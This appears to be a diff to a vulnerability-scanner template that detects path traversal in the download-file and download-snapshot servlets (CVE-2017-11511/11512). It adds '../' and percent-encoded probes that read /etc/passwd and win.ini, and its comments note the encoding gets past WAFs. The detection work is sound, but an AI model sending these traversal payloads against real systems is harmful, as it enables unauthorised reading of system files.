@@ -18,9 +18,12 @@
 # Beyond the NASL, which only probes download-file:
 #   - download-snapshot (CVE-2017-11511) is probed too, so a build where only
 #     that servlet is reachable is not missed;
-#   - each payload is also sent with the backslashes percent-encoded (%5c), for
-#     front ends / newer Tomcat connectors that reject a raw "\" in the
-#     request line (400) — the servlet sees the same decoded parameter;
+#   - the /etc/passwd probes traverse with "../" — the NASL sends "..\" for
+#     every file, which a Linux JVM treats as a plain file name, so Linux
+#     installs were never detected;
+#   - each payload is also sent percent-encoded (%5c / %2f), for front ends /
+#     newer Tomcat connectors that reject a raw "\" in the request line (400)
+#     — the servlet sees the same decoded parameter;
 #   - the match requires an HTTP 200 status line, and win.ini must show both
 #     the [fonts] and [extensions] sections (not a lone word).
 #
@@ -61,17 +64,21 @@ steps:
     loop:
       var: probe
       over:
+        # java.io.File only splits on "\" on Windows: the win.ini items use the
+        # NASL "..\" traversal, the /etc/passwd items use "../" (a "..\" chain
+        # is a literal file name on a Linux JVM — the NASL misses Linux installs).
         # CVE-2017-11512 — download-file, NASL payload (crap("..\", 30) + file)
         - 'download-file?basedir=4&filepath=..\..\..\..\..\..\..\..\..\..\windows/win.ini'
-        - 'download-file?basedir=4&filepath=..\..\..\..\..\..\..\..\..\..\etc/passwd'
+        - 'download-file?basedir=4&filepath=../../../../../../../../../../etc/passwd'
         # CVE-2017-11511 — download-snapshot, same traversal in name=
         - 'download-snapshot?name=..\..\..\..\..\..\..\..\..\..\windows/win.ini'
-        - 'download-snapshot?name=..\..\..\..\..\..\..\..\..\..\etc/passwd'
-        # Same four with %5c-encoded backslashes (strict request-line parsers)
+        - 'download-snapshot?name=../../../../../../../../../../etc/passwd'
+        # Same four percent-encoded (%5c / %2f): strict request-line parsers
+        # reject a raw "\", WAFs often match a literal "../"
         - 'download-file?basedir=4&filepath=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini'
-        - 'download-file?basedir=4&filepath=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd'
+        - 'download-file?basedir=4&filepath=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd'
         - 'download-snapshot?name=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows/win.ini'
-        - 'download-snapshot?name=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd'
+        - 'download-snapshot?name=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc/passwd'
 
   - id: file-content-match
     action: match
